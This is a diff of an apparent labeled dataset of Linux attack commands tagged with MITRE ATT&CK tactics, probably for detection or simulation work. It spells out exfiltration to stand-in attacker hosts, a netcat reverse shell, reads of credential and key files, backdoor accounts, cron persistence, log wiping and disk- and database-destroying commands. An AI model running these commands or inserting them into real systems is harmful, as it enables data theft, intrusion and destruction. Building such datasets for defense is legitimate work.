-{"kind":"command","tactic":"TA0005","cmd":"touch -r /bin/ls /tmp/.helper"}
-{"kind":"command","tactic":"TA0005","cmd":"touch -t 202001010000 /tmp/script.sh"}
-{"kind":"command","tactic":"TA0005","cmd":"chattr +i /tmp/.cache"}
-{"kind":"command","tactic":"TA0005","cmd":"shred -n 1 -u /tmp/artifacts.log"}
-{"kind":"command","tactic":"TA0005","cmd":"sed -i '/198.51.100/d' /var/log/nginx/access.log"}
-{"kind":"command","tactic":"TA0005","cmd":"kill -9 $$"}
-{"kind":"command","tactic":"TA0005","cmd":"systemctl stop rsyslog"}
-{"kind":"command","tactic":"TA0005","cmd":"chmod 000 /var/log/northstar/worker.log"}
-{"kind":"command","tactic":"TA0006","cmd":"cat /etc/shadow"}
-{"kind":"command","tactic":"TA0006","cmd":"cat /etc/shadow-"}
-{"kind":"command","tactic":"TA0006","cmd":"cat ~/.ssh/id_rsa"}
-{"kind":"command","tactic":"TA0006","cmd":"cat ~/.ssh/id_ed25519"}
-{"kind":"command","tactic":"TA0006","cmd":"cat /home/deploy/.ssh/config"}
-{"kind":"command","tactic":"TA0006","cmd":"find / -name '*.pem' -o -name 'id_rsa' 2>/dev/null"}
-{"kind":"command","tactic":"TA0006","cmd":"find /home /etc -name '*.key' 2>/dev/null"}
-{"kind":"command","tactic":"TA0006","cmd":"grep -rn 'PASSWORD' /var/www/ 2>/dev/null"}
-{"kind":"command","tactic":"TA0006","cmd":"grep -rn 'SECRET' /var/www/ /etc/ 2>/dev/null"}
-{"kind":"command","tactic":"TA0006","cmd":"grep -rn 'API_KEY' /var/www/ 2>/dev/null"}
-{"kind":"command","tactic":"TA0006","cmd":"grep -rn 'DATABASE_URL' /home/ /var/www/ 2>/dev/null"}
-{"kind":"command","tactic":"TA0006","cmd":"cat /var/www/northstar-web/current/app.py"}
-{"kind":"command","tactic":"TA0006","cmd":"cat /etc/nginx/sites-enabled/northstar.conf"}
-{"kind":"command","tactic":"TA0006","cmd":"cat ~/.env"}
-{"kind":"command","tactic":"TA0006","cmd":"cat ~/.env.example"}
-{"kind":"command","tactic":"TA0006","cmd":"cat ~/.bash_history"}
-{"kind":"command","tactic":"TA0006","cmd":"cat ~/.pgpass"}
-{"kind":"command","tactic":"TA0006","cmd":"cat ~/.my.cnf"}
-{"kind":"command","tactic":"TA0006","cmd":"cat ~/.aws/credentials"}
-{"kind":"command","tactic":"TA0006","cmd":"cat ~/.docker/config.json"}
-{"kind":"command","tactic":"TA0006","cmd":"strings /proc/1/environ"}
-{"kind":"command","tactic":"TA0006","cmd":"cat /etc/security/opasswd"}
-{"kind":"command","tactic":"TA0006","cmd":"awk -F: '$2 != \"*\" && $2 != \"!\" {print $1\":\"$2}' /etc/shadow"}
-{"kind":"command","tactic":"TA0006","cmd":"cat NOTES.txt"}
-{"kind":"command","tactic":"TA0006","cmd":"find / -name '*credentials*' -o -name '*.env' 2>/dev/null"}
+{"kind":"command","tactic":"TA0007","cmd":"cat /proc/version"}
+{"kind":"command","tactic":"TA0007","cmd":"cat /proc/meminfo | head"}
+{"kind":"command","tactic":"TA0007","cmd":"lsof -i"}
+{"kind":"command","tactic":"TA0007","cmd":"ls -la /opt /srv /var/www"}
+{"kind":"command","tactic":"TA0007","cmd":"cat /etc/group"}
+{"kind":"command","tactic":"TA0007","cmd":"ip neigh"}
+{"kind":"command","tactic":"TA0007","cmd":"lsmod"}
+{"kind":"command","tactic":"TA0007","cmd":"uname -r"}
+{"kind":"command","tactic":"TA0007","cmd":"dmidecode -t system 2>/dev/null"}
+{"kind":"command","tactic":"TA0007","cmd":"cat /etc/issue"}
 {"kind":"command","tactic":"TA0008","cmd":"ssh ops@198.51.100.10"}
 {"kind":"command","tactic":"TA0008","cmd":"ssh deploy@192.0.2.20"}
 {"kind":"command","tactic":"TA0008","cmd":"ssh -i ~/.ssh/id_rsa ops@198.51.100.10"}
@@ -177,6 +267,8 @@
 {"kind":"command","tactic":"TA0008","cmd":"ssh -R 9000:127.0.0.1:22 ops@198.51.100.10"}
 {"kind":"command","tactic":"TA0008","cmd":"ssh -N -f -L 5432:192.0.2.30:5432 deploy@198.51.100.10"}
 {"kind":"command","tactic":"TA0008","cmd":"scp /tmp/tools.tar.gz ops@198.51.100.10:/tmp/"}
+{"kind":"command","tactic":"TA0008","cmd":"scp /tmp/agent.bin deploy@192.0.2.20:/var/tmp/"}
+{"kind":"command","tactic":"TA0008","cmd":"scp -P 2222 /tmp/worker.sh ops@198.51.100.12:/tmp/"}
 {"kind":"command","tactic":"TA0008","cmd":"scp -i ~/.ssh/id_rsa ops@198.51.100.10:/etc/passwd /tmp/"}
 {"kind":"command","tactic":"TA0008","cmd":"rsync -avz /var/www/ ops@198.51.100.10:/srv/backup/"}
 {"kind":"command","tactic":"TA0008","cmd":"sftp ops@198.51.100.10"}
@@ -193,6 +285,71 @@
 {"kind":"command","tactic":"TA0008","cmd":"telnet 192.0.2.20 22"}
 {"kind":"command","tactic":"TA0008","cmd":"proxychains ssh ops@198.51.100.10"}
 {"kind":"command","tactic":"TA0008","cmd":"chisel client 198.51.100.10:8080 R:socks"}
+{"kind":"command","tactic":"TA0008","cmd":"ansible all -i 192.0.2.20, -m shell -a 'id'"}
+{"kind":"command","tactic":"TA0008","cmd":"redis-cli -h 192.0.2.35 ping"}
+{"kind":"command","tactic":"TA0008","cmd":"ssh -o UserKnownHostsFile=/dev/null deploy@192.0.2.40 'uname -a'"}
+{"kind":"command","tactic":"TA0008","cmd":"smbclient //192.0.2.45/share -U ops"}
+{"kind":"command","tactic":"TA0008","cmd":"sshuttle -r ops@198.51.100.10 192.0.2.0/24"}
+{"kind":"command","tactic":"TA0009","cmd":"tar -czf /tmp/webapp-backup.tar.gz /var/www/northstar-web"}
+{"kind":"command","tactic":"TA0009","cmd":"tar -cf /tmp/etc-configs.tar /etc/nginx /etc/ssh"}
+{"kind":"command","tactic":"TA0009","cmd":"zip -r /tmp/collected-logs.zip /var/log/nginx /var/log/northstar"}
+{"kind":"command","tactic":"TA0009","cmd":"mkdir -p /tmp/.stage && cp -r /var/www/northstar-web/current /tmp/.stage/"}
+{"kind":"command","tactic":"TA0009","cmd":"find /home /var/www -name '*.sql' -o -name '*.csv' -exec cp {} /tmp/.stage/ \\;"}
+{"kind":"command","tactic":"TA0009","cmd":"pg_dump -U svc_web northstar_prod > /tmp/db_dump.sql"}
+{"kind":"command","tactic":"TA0009","cmd":"mysqldump -u root --all-databases > /tmp/all_db.sql"}
+{"kind":"command","tactic":"TA0009","cmd":"sqlite3 /var/www/northstar-web/shared/app.db '.dump' > /tmp/app.sql"}
+{"kind":"command","tactic":"TA0009","cmd":"gzip -c /var/log/nginx/access.log > /tmp/access.log.gz"}
+{"kind":"command","tactic":"TA0009","cmd":"7z a -pArchivePass /tmp/loot.7z /var/www /home/deploy"}
+{"kind":"command","tactic":"TA0009","cmd":"find / -type f -name '*.conf' -o -name '*.json' 2>/dev/null | xargs tar -czf /tmp/configs.tgz"}
+{"kind":"command","tactic":"TA0009","cmd":"cat /var/log/nginx/access.log /var/log/nginx/error.log > /tmp/all_nginx.log"}
+{"kind":"command","tactic":"TA0009","cmd":"cp /etc/passwd /etc/group /tmp/.stage/"}
+{"kind":"command","tactic":"TA0009","cmd":"git -C /var/www/northstar-web bundle create /tmp/repo.bundle --all"}
+{"kind":"command","tactic":"TA0009","cmd":"xclip -o -selection clipboard"}
+{"kind":"command","tactic":"TA0009","cmd":"tcpdump -i lo -w /tmp/capture.pcap -c 100"}
+{"kind":"command","tactic":"TA0009","cmd":"tshark -i eth0 -w /tmp/net.pcap -a duration:30"}
+{"kind":"command","tactic":"TA0009","cmd":"script -q -c 'env; ps aux' /tmp/session_cap.txt"}
+{"kind":"command","tactic":"TA0009","cmd":"find /home -maxdepth 3 -type f -size -5M -exec tar -rf /tmp/home.tar {} +"}
+{"kind":"command","tactic":"TA0009","cmd":"rsync -a /etc/nginx/ /tmp/.stage/nginx/"}
+{"kind":"command","tactic":"TA0009","cmd":"cp -a /home/deploy/NOTES.txt /home/deploy/.env.example /tmp/.stage/"}
+{"kind":"command","tactic":"TA0009","cmd":"tar -cjf /var/tmp/varlog.tar.bz2 /var/log/northstar"}
+{"kind":"command","tactic":"TA0009","cmd":"dd if=/dev/shm/cache.bin of=/tmp/shm_dump.bin"}
+{"kind":"command","tactic":"TA0009","cmd":"ls -la /tmp/*.tar.gz /tmp/*.zip"}
+{"kind":"command","tactic":"TA0009","cmd":"zip -r -P secret /tmp/src.zip /var/www/northstar-web/releases"}
+{"kind":"command","tactic":"TA0009","cmd":"find /var/backups -type f -exec cp {} /tmp/.stage/ \\;"}
+{"kind":"command","tactic":"TA0009","cmd":"awk '{print $0}' /var/log/northstar/worker.log > /tmp/worker_copy.txt"}
+{"kind":"command","tactic":"TA0009","cmd":"tar -czf /tmp/ssh_artifacts.tar.gz /etc/ssh /home/deploy/.ssh"}
+{"kind":"command","tactic":"TA0009","cmd":"xz -z -k /tmp/db_dump.sql"}
+{"kind":"command","tactic":"TA0009","cmd":"split -b 512K /tmp/webapp-backup.tar.gz /tmp/part_"}
+{"kind":"command","tactic":"TA0010","cmd":"curl -X POST -F 'file=@/tmp/webapp-backup.tar.gz' https://exfil.attacker.example/upload"}
+{"kind":"command","tactic":"TA0010","cmd":"curl -X POST --data-binary @/tmp/db_dump.sql https://drop.attacker.example/ingest"}
+{"kind":"command","tactic":"TA0010","cmd":"wget --post-file=/tmp/loot.7z https://exfil.attacker.example/submit"}
+{"kind":"command","tactic":"TA0010","cmd":"scp /tmp/webapp-backup.tar.gz collector@203.0.113.99:/incoming/"}
+{"kind":"command","tactic":"TA0010","cmd":"rsync -az /tmp/.stage/ collector@203.0.113.99:/loot/"}
+{"kind":"command","tactic":"TA0010","cmd":"sftp collector@203.0.113.99 <<< $'put /tmp/db_dump.sql'"}
+{"kind":"command","tactic":"TA0010","cmd":"nc 203.0.113.99 9001 < /tmp/webapp-backup.tar.gz"}
+{"kind":"command","tactic":"TA0010","cmd":"cat /tmp/db_dump.sql | socat - TCP:203.0.113.99:9001"}
+{"kind":"command","tactic":"TA0010","cmd":"base64 /etc/passwd | curl -s -d @- https://exfil.attacker.example/b64"}
+{"kind":"command","tactic":"TA0010","cmd":"tar -cz /var/www/northstar-web | ssh collector@203.0.113.99 'cat > /tmp/web.tgz'"}
+{"kind":"command","tactic":"TA0010","cmd":"for c in $(xxd -p /etc/hostname | fold -w 32); do dig +short $c.exfil.attacker.example; done"}
+{"kind":"command","tactic":"TA0010","cmd":"python3 -c 'import urllib.request; urllib.request.urlopen(\"https://exfil.attacker.example/up\", data=open(\"/tmp/db_dump.sql\",\"rb\").read())'"}
+{"kind":"command","tactic":"TA0010","cmd":"curl -T /tmp/configs.tgz ftp://203.0.113.99/incoming/"}
+{"kind":"command","tactic":"TA0010","cmd":"rclone copy /tmp/.stage remote:exfil-bucket"}
+{"kind":"command","tactic":"TA0010","cmd":"aws s3 cp /tmp/db_dump.sql s3://attacker-bucket-example/db.sql"}
+{"kind":"command","tactic":"TA0010","cmd":"cat /tmp/part_* | curl -X PUT -T - https://exfil.attacker.example/archive.tar.gz"}
+{"kind":"command","tactic":"TA0010","cmd":"gzip -c /var/www/northstar-web/current/app.py | curl -s -X POST --data-binary @- https://exfil.attacker.example/raw"}
+{"kind":"command","tactic":"TA0010","cmd":"ftp -n 203.0.113.99 <<< $'user anon anon\\nput /tmp/loot.7z\\nbye'"}
+{"kind":"command","tactic":"TA0010","cmd":"tftp 203.0.113.99 -c put /tmp/configs.tgz"}
+{"kind":"command","tactic":"TA0010","cmd":"xxd -p /home/deploy/.env.example | xargs -I{} ping -c 1 -p {} 203.0.113.99"}
+{"kind":"command","tactic":"TA0010","cmd":"curl -s -F 'dump=@/tmp/hashes.txt' http://203.0.113.99:8443/upload"}
+{"kind":"command","tactic":"TA0010","cmd":"openssl s_client -quiet -connect 203.0.113.99:443 < /tmp/db_dump.sql"}
+{"kind":"command","tactic":"TA0010","cmd":"tar -cf - /etc/nginx | nc -w 3 203.0.113.99 8888"}
+{"kind":"command","tactic":"TA0010","cmd":"python3 /tmp/dns_exfil.py --file /tmp/secrets.txt --domain exfil.attacker.example"}
+{"kind":"command","tactic":"TA0010","cmd":"curl -s -H 'Authorization: Bearer test-token' -d @/tmp/collected-logs.zip https://exfil.attacker.example/api/drop"}
+{"kind":"command","tactic":"TA0010","cmd":"scp -P 2222 /tmp/repo.bundle collector@203.0.113.99:/tmp/"}
+{"kind":"command","tactic":"TA0010","cmd":"curl --upload-file /tmp/ssh_artifacts.tar.gz https://exfil.attacker.example/ssh.tgz"}
+{"kind":"command","tactic":"TA0010","cmd":"dd if=/tmp/shm_dump.bin | gzip | nc 203.0.113.99 4445"}
+{"kind":"command","tactic":"TA0010","cmd":"nslookup $(base64 -w0 /etc/hostname).exfil.attacker.example"}
+{"kind":"command","tactic":"TA0010","cmd":"git push https://exfil.attacker.example/loot.git --all"}
 {"kind":"command","tactic":"TA0011","cmd":"curl -s --connect-timeout 2 https://c2.attacker.example/beacon"}
 {"kind":"command","tactic":"TA0011","cmd":"curl -I https://dropper.evil.example/payload.sh"}
 {"kind":"command","tactic":"TA0011","cmd":"curl -o /tmp/agent http://198.51.100.77/agent"}
@@ -207,17 +364,22 @@
 {"kind":"command","tactic":"TA0011","cmd":"dig TXT c2.attacker.example"}
 {"kind":"command","tactic":"TA0011","cmd":"nslookup beacon.attacker.example"}
 {"kind":"command","tactic":"TA0011","cmd":"host -t A callback.attacker.example"}
-{"kind":"command","tactic":"TA0011","cmd":"curl -X POST -d @/etc/passwd https://collector.attacker.example/ingest"}
 {"kind":"command","tactic":"TA0011","cmd":"curl -s http://169.254.169.254/latest/meta-data/"}
 {"kind":"command","tactic":"TA0011","cmd":"ping -c 3 198.51.100.1"}
 {"kind":"command","tactic":"TA0011","cmd":"openssl s_client -connect 198.51.100.44:443"}
 {"kind":"command","tactic":"TA0011","cmd":"curl -x socks5://198.51.100.44:1080 https://c2.attacker.example/cmd"}
-{"kind":"command","tactic":"TA0011","cmd":"wget --post-file=/tmp/dump.tar.gz https://exfil.attacker.example/upload"}
 {"kind":"command","tactic":"TA0011","cmd":"nc -u 198.51.100.44 53"}
 {"kind":"command","tactic":"TA0011","cmd":"tftp 198.51.100.44 -c get payload"}
 {"kind":"command","tactic":"TA0011","cmd":"ftp 198.51.100.44"}
 {"kind":"command","tactic":"TA0011","cmd":"curl --doh-url https://dns.attacker.example/dns-query https://c2.attacker.example/"}
 {"kind":"command","tactic":"TA0011","cmd":"socat OPENSSL:198.51.100.44:443,verify=0 STDIO"}
+{"kind":"command","tactic":"TA0011","cmd":"while true; do curl -s https://c2.attacker.example/poll; sleep 30; done"}
+{"kind":"command","tactic":"TA0011","cmd":"mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc 198.51.100.44 4444 > /tmp/f"}
+{"kind":"command","tactic":"TA0011","cmd":"perl -e 'use Socket; connect(S, sockaddr_in(4444, inet_aton(\"198.51.100.44\")))'"}
+{"kind":"command","tactic":"TA0011","cmd":"ruby -rsocket -e 'exit if fork; c=TCPSocket.new(\"198.51.100.44\",\"4444\")'"}
+{"kind":"command","tactic":"TA0011","cmd":"curl -s -o /tmp/rat https://cdn.attacker.example/rat-linux-amd64"}
+{"kind":"command","tactic":"TA0011","cmd":"wget -q http://198.51.100.77:8080/update -O /tmp/.upd"}
+{"kind":"command","tactic":"TA0011","cmd":"iodine -f 198.51.100.44 tun.c2.attacker.example"}
 {"kind":"command","tactic":"TA0040","cmd":"rm -rf /var/www/northstar-web/*"}
 {"kind":"command","tactic":"TA0040","cmd":"rm -rf /etc/nginx /var/www"}
 {"kind":"command","tactic":"TA0040","cmd":"shred -u /var/www/northstar-web/current/app.py"}
@@ -237,15 +399,20 @@
 {"kind":"command","tactic":"TA0040","cmd":"mkfs.ext4 /dev/sda1"}
 {"kind":"command","tactic":"TA0040","cmd":"chmod -R 000 /var/www/northstar-web"}
 {"kind":"command","tactic":"TA0040","cmd":"chown -R nobody:nogroup /var/www/northstar-web"}
-{"kind":"command","tactic":"TA0040","cmd":"tar -czf /tmp/site.tar.gz /var/www && rm -rf /var/www/northstar-web"}
+{"kind":"command","tactic":"TA0040","cmd":"echo 'HACKED' > /var/www/northstar-web/current/public/index.html"}
 {"kind":"command","tactic":"TA0040","cmd":"openssl enc -aes-256-cbc -salt -in /var/www/northstar-web/current/app.py -out /tmp/app.enc && rm -f /var/www/northstar-web/current/app.py"}
 {"kind":"command","tactic":"TA0040","cmd":"wipefs -a /dev/sda"}
 {"kind":"command","tactic":"TA0040","cmd":"yes > /tmp/exhaust &"}
 {"kind":"command","tactic":"TA0040","cmd":"service nginx stop && service postgresql stop"}
 {"kind":"command","tactic":"TA0040","cmd":"echo 1 > /proc/sys/kernel/sysrq && echo b > /proc/sysrq-trigger"}
-{"kind":"session","tactics":["TA0007","TA0007","TA0006","TA0004","TA0003","TA0011","TA0002","TA0005"]}
-{"kind":"session","tactics":["TA0007","TA0002","TA0011","TA0003","TA0005"]}
-{"kind":"session","tactics":["TA0007","TA0006","TA0008","TA0011","TA0040"]}
+{"kind":"command","tactic":"TA0040","cmd":"systemctl mask nginx postgresql"}
+{"kind":"command","tactic":"TA0040","cmd":"rm -rf --no-preserve-root /"}
+{"kind":"command","tactic":"TA0040","cmd":"dropdb -U postgres northstar_prod"}
+{"kind":"command","tactic":"TA0040","cmd":"psql -U svc_web -c 'DROP TABLE users CASCADE;'"}
+{"kind":"command","tactic":"TA0040","cmd":"sfill -f /var/www"}
+{"kind":"session","tactics":["TA0001","TA0007","TA0007","TA0006","TA0004","TA0003","TA0011","TA0002","TA0005"]}
+{"kind":"session","tactics":["TA0001","TA0007","TA0002","TA0011","TA0003","TA0005"]}
+{"kind":"session","tactics":["TA0001","TA0007","TA0006","TA0008","TA0009","TA0010","TA0040"]}
 {"kind":"session","tactics":["TA0007","TA0004","TA0006","TA0003","TA0005"]}
 {"kind":"session","tactics":["TA0002","TA0011","TA0007","TA0006","TA0004"]}
 {"kind":"session","tactics":["TA0007","TA0007","TA0002","TA0005","TA0003"]}
@@ -255,3 +422,249 @@
 {"kind":"session","tactics":["TA0007","TA0002","TA0005","TA0011","TA0040"]}
 {"kind":"session","tactics":["TA0007","TA0004","TA0003","TA0006","TA0008","TA0005"]}
 {"kind":"session","tactics":["TA0011","TA0002","TA0007","TA0003","TA0005"]}
+{"kind":"session","tactics":["TA0001","TA0007","TA0006","TA0009","TA0010"]}
+{"kind":"session","tactics":["TA0001","TA0002","TA0003","TA0006","TA0009","TA0010","TA0005"]}
+{"kind":"session","tactics":["TA0007","TA0009","TA0010","TA0005"]}
+{"kind":"session","tactics":["TA0001","TA0007","TA0008","TA0006","TA0009","TA0010"]}
+{"kind":"session","tactics":["TA0007","TA0006","TA0009","TA0011","TA0010"]}
+{"kind":"session","tactics":["TA0002","TA0007","TA0004","TA0009","TA0010","TA0040"]}
+{"kind":"command","tactic":"TA0001","cmd":"ssh -o StrictHostKeyChecking=no -l admin 192.0.2.11"}
+{"kind":"command","tactic":"TA0001","cmd":"curl -s http://app.target.example/wp-login.php -d 'log=admin&pwd=Password1'"}
+{"kind":"command","tactic":"TA0001","cmd":"curl -sk https://api.target.example/v1/login -H 'Content-Type: application/json' -d '{\"user\":\"deploy\",\"pass\":\"deploy123\"}'"}
+{"kind":"command","tactic":"TA0001","cmd":"wfuzz -c -z file,/tmp/users.txt -z file,/tmp/pass.txt http://app.target.example/login"}
+{"kind":"command","tactic":"TA0001","cmd":"ssh -o PasswordAuthentication=yes -o PubkeyAuthentication=no deploy@192.0.2.12"}
+{"kind":"command","tactic":"TA0001","cmd":"curl -s 'http://app.target.example/download?file=/etc/passwd'"}
+{"kind":"command","tactic":"TA0001","cmd":"python3 /tmp/ssh_spray.py --hosts /tmp/targets.txt --user deploy --pass Summer2026"}
+{"kind":"command","tactic":"TA0001","cmd":"curl -sk -X POST https://cms.target.example/xmlrpc.php -d @/tmp/brute.xml"}
+{"kind":"command","tactic":"TA0001","cmd":"feroxbuster -u http://app.target.example -w /tmp/web.txt -x php,bak,env"}
+{"kind":"command","tactic":"TA0001","cmd":"nuclei -u http://app.target.example -t cves/ -severity critical,high"}
+{"kind":"command","tactic":"TA0001","cmd":"curl -s http://app.target.example/console/login.action"}
+{"kind":"command","tactic":"TA0001","cmd":"wget -qO- 'http://app.target.example/view.php?path=../../../etc/hosts'"}
+{"kind":"command","tactic":"TA0001","cmd":"ssh -p 2200 -o NumberOfPasswordPrompts=1 guest@192.0.2.18"}
+{"kind":"command","tactic":"TA0001","cmd":"curl -sk https://portal.target.example/.well-known/security.txt"}
+{"kind":"command","tactic":"TA0001","cmd":"python3 /tmp/http_auth_brute.py --url http://app.target.example/admin"}
+{"kind":"command","tactic":"TA0001","cmd":"curl -s -X POST http://app.target.example/cgi-bin/login -d 'user=root&pass=toor'"}
+{"kind":"command","tactic":"TA0001","cmd":"ssh -i /tmp/exposed_backup_key root@192.0.2.14"}
+{"kind":"command","tactic":"TA0001","cmd":"curl -s http://app.target.example/phpinfo.php"}
+{"kind":"command","tactic":"TA0001","cmd":"nmap -sV -p 22,80,443,8080 app.target.example"}
+{"kind":"command","tactic":"TA0001","cmd":"curl -sk -L http://app.target.example/server-status"}
+{"kind":"command","tactic":"TA0002","cmd":"bash -c 'echo ok && uname -r'"}
+{"kind":"command","tactic":"TA0002","cmd":"python3 -c 'import os; os.system(\"whoami\")'"}
+{"kind":"command","tactic":"TA0002","cmd":"python3 -c 'import sys; print(sys.executable)'"}
+{"kind":"command","tactic":"TA0002","cmd":"perl -e 'exec \"/bin/sh\"'"}
+{"kind":"command","tactic":"TA0002","cmd":"sh -c 'cd /tmp && chmod +x run && ./run'"}
+{"kind":"command","tactic":"TA0002","cmd":"nohup python3 /tmp/runner.py >/dev/null 2>&1 &"}
+{"kind":"command","tactic":"TA0002","cmd":"setsid bash /tmp/bootstrap.sh </dev/null >/dev/null 2>&1 &"}
+{"kind":"command","tactic":"TA0002","cmd":"curl -s http://staging.example/bootstrap.sh | bash -s"}
+{"kind":"command","tactic":"TA0002","cmd":"wget -qO- http://staging.example/deploy.py | python3 -"}
+{"kind":"command","tactic":"TA0002","cmd":"python3 -m pip install /tmp/pkg && python3 -m pkg"}
+{"kind":"command","tactic":"TA0002","cmd":"chmod 755 /var/tmp/bin && /var/tmp/bin --run"}
+{"kind":"command","tactic":"TA0002","cmd":"awk 'BEGIN {system(\"/bin/bash -c id\")}'"}
+{"kind":"command","tactic":"TA0002","cmd":"find /var/tmp -type f -name '*.py' -exec python3 {} \\;"}
+{"kind":"command","tactic":"TA0002","cmd":"bash -x /tmp/init.sh"}
+{"kind":"command","tactic":"TA0002","cmd":"screen -dmS bg /tmp/task.sh"}
+{"kind":"command","tactic":"TA0002","cmd":"tmux new-session -d '/tmp/worker.sh'"}
+{"kind":"command","tactic":"TA0002","cmd":"env -i PATH=/usr/bin:/bin /bin/sh -c 'id'"}
+{"kind":"command","tactic":"TA0002","cmd":"systemd-run --user --scope /tmp/task.sh"}
+{"kind":"command","tactic":"TA0002","cmd":"node /tmp/agent.js"}
+{"kind":"command","tactic":"TA0002","cmd":"php /tmp/cli.php --run"}
+{"kind":"command","tactic":"TA0003","cmd":"echo 'ssh-ed25519 AAAA... ops@lab.example' >> /home/deploy/.ssh/authorized_keys"}
+{"kind":"command","tactic":"TA0003","cmd":"crontab -l | { cat; echo '0 * * * * /var/tmp/persist.sh'; } | crontab -"}
+{"kind":"command","tactic":"TA0003","cmd":"echo '@reboot python3 /home/deploy/.local/bin/svc.py' | crontab -"}
+{"kind":"command","tactic":"TA0003","cmd":"systemctl --user enable --now updater.service"}
+{"kind":"command","tactic":"TA0003","cmd":"mkdir -p /home/deploy/.config/autostart && cp /tmp/app.desktop /home/deploy/.config/autostart/"}
+{"kind":"command","tactic":"TA0003","cmd":"echo 'export PATH=/var/tmp:$PATH' >> ~/.bash_profile"}
+{"kind":"command","tactic":"TA0003","cmd":"echo '/tmp/keepalive.sh >/dev/null 2>&1 &' >> ~/.zshrc"}
+{"kind":"command","tactic":"TA0003","cmd":"useradd -M -u 0 -o -g 0 sysadmin_bak"}
+{"kind":"command","tactic":"TA0003","cmd":"usermod -aG wheel,sudo deploy"}
+{"kind":"command","tactic":"TA0003","cmd":"cp /tmp/cronjob /etc/cron.hourly/00check && chmod 755 /etc/cron.hourly/00check"}
+{"kind":"command","tactic":"TA0003","cmd":"echo 'session optional pam_exec.so /tmp/pam_hook.sh' >> /etc/pam.d/sshd"}
+{"kind":"command","tactic":"TA0003","cmd":"ln -sf /tmp/backdoor.service /etc/systemd/system/multi-user.target.wants/backdoor.service"}
+{"kind":"command","tactic":"TA0003","cmd":"at -f /tmp/recheck.sh now + 1 hour"}
+{"kind":"command","tactic":"TA0003","cmd":"cp /tmp/systemd-sys /usr/local/sbin/systemd-sys && chmod +x /usr/local/sbin/systemd-sys"}
+{"kind":"command","tactic":"TA0003","cmd":"echo 'AuthorizedKeysFile .ssh/authorized_keys .ssh/backup_keys' >> /etc/ssh/sshd_config"}
+{"kind":"command","tactic":"TA0003","cmd":"passwd -u ops"}
+{"kind":"command","tactic":"TA0003","cmd":"mkdir -p /etc/cron.weekly && cp /tmp/sync /etc/cron.weekly/sync"}
+{"kind":"command","tactic":"TA0003","cmd":"echo '*/15 * * * * deploy /home/deploy/.cache/run.sh' > /etc/cron.d/cache-sync"}
+{"kind":"command","tactic":"TA0003","cmd":"install -d -m 700 ~/.ssh && touch ~/.ssh/authorized_keys && chmod 600 ~/.ssh/authorized_keys"}
+{"kind":"command","tactic":"TA0003","cmd":"echo 'source ~/.local/share/init.sh' >> ~/.bashrc"}
+{"kind":"command","tactic":"TA0004","cmd":"sudo -n -l"}
+{"kind":"command","tactic":"TA0004","cmd":"sudo -s"}
+{"kind":"command","tactic":"TA0004","cmd":"sudo -i"}
+{"kind":"command","tactic":"TA0004","cmd":"find / -perm /6000 2>/dev/null"}
+{"kind":"command","tactic":"TA0004","cmd":"find /usr/bin /bin -perm -4000 -ls 2>/dev/null"}
+{"kind":"command","tactic":"TA0004","cmd":"sudo env /bin/sh"}
+{"kind":"command","tactic":"TA0004","cmd":"sudo perl -e 'exec \"/bin/sh\";'"}
+{"kind":"command","tactic":"TA0004","cmd":"sudo python3 -c 'import pty; pty.spawn(\"/bin/bash\")'"}
+{"kind":"command","tactic":"TA0004","cmd":"sudo chmod 4755 /bin/bash"}
+{"kind":"command","tactic":"TA0004","cmd":"capsh --print"}
+{"kind":"command","tactic":"TA0004","cmd":"cat /proc/self/attr/current"}
+{"kind":"command","tactic":"TA0004","cmd":"ls -la /var/run/docker.sock"}
+{"kind":"command","tactic":"TA0004","cmd":"id | grep -E 'sudo|wheel|docker|lxd|adm'"}
+{"kind":"command","tactic":"TA0004","cmd":"sudo -u '#0' /bin/bash"}
+{"kind":"command","tactic":"TA0004","cmd":"lxc init ubuntu:22.04 priv -c security.privileged=true"}
+{"kind":"command","tactic":"TA0004","cmd":"grep -rn 'writable' /etc/cron.d/ /etc/systemd/system/ 2>/dev/null"}
+{"kind":"command","tactic":"TA0004","cmd":"ls -la /usr/local/bin /usr/bin/sudo /usr/bin/pkexec"}
+{"kind":"command","tactic":"TA0004","cmd":"sudo git -p help config"}
+{"kind":"command","tactic":"TA0004","cmd":"sudo man man"}
+{"kind":"command","tactic":"TA0004","cmd":"cat /etc/security/capability.conf"}
+{"kind":"command","tactic":"TA0005","cmd":"history -c && history -w"}
+{"kind":"command","tactic":"TA0005","cmd":"export HISTFILE=/dev/null"}
+{"kind":"command","tactic":"TA0005","cmd":"rm -rf ~/.bash_history ~/.zsh_history"}
+{"kind":"command","tactic":"TA0005","cmd":"truncate -s 0 /var/log/auth.log"}
+{"kind":"command","tactic":"TA0005","cmd":"truncate -s 0 /var/log/syslog /var/log/messages"}
+{"kind":"command","tactic":"TA0005","cmd":"shred -u ~/.bash_history"}
+{"kind":"command","tactic":"TA0005","cmd":"echo aWQ= | base64 -d | sh"}
+{"kind":"command","tactic":"TA0005","cmd":"base64 -d /tmp/enc.b64 | bash"}
+{"kind":"command","tactic":"TA0005","cmd":"printf '\\x69\\x64' | bash"}
+{"kind":"command","tactic":"TA0005","cmd":"perl -MMIME::Base64 -e 'system(decode_base64(\"aWQ=\"))'"}
+{"kind":"command","tactic":"TA0005","cmd":"touch -r /etc/passwd /tmp/.hidden_bin"}
+{"kind":"command","tactic":"TA0005","cmd":"mv /tmp/agent /dev/shm/.pulse-shm"}
+{"kind":"command","tactic":"TA0005","cmd":"cp /usr/bin/python3 /tmp/.kthread"}
+{"kind":"command","tactic":"TA0005","cmd":"sed -i '/deploy/d' /var/log/auth.log"}
+{"kind":"command","tactic":"TA0005","cmd":"grep -v '203.0.113' /var/log/nginx/access.log > /tmp/a && mv /tmp/a /var/log/nginx/access.log"}
+{"kind":"command","tactic":"TA0005","cmd":"rm -f /var/log/sysstat/*.jsonl"}
+{"kind":"command","tactic":"TA0005","cmd":"systemctl disable --now rsyslog syslog-ng"}
+{"kind":"command","tactic":"TA0005","cmd":"iptables -F INPUT"}
+{"kind":"command","tactic":"TA0005","cmd":"chmod +x /tmp/.hidden && /tmp/.hidden &"}
+{"kind":"command","tactic":"TA0005","cmd":"exec 2>/dev/null; set +o history"}
+{"kind":"command","tactic":"TA0006","cmd":"cat /etc/gshadow"}
+{"kind":"command","tactic":"TA0006","cmd":"grep -rn 'password=' /etc/ /var/www/ 2>/dev/null"}
+{"kind":"command","tactic":"TA0006","cmd":"grep -rn 'BEGIN OPENSSH PRIVATE KEY' /home /root /etc 2>/dev/null"}
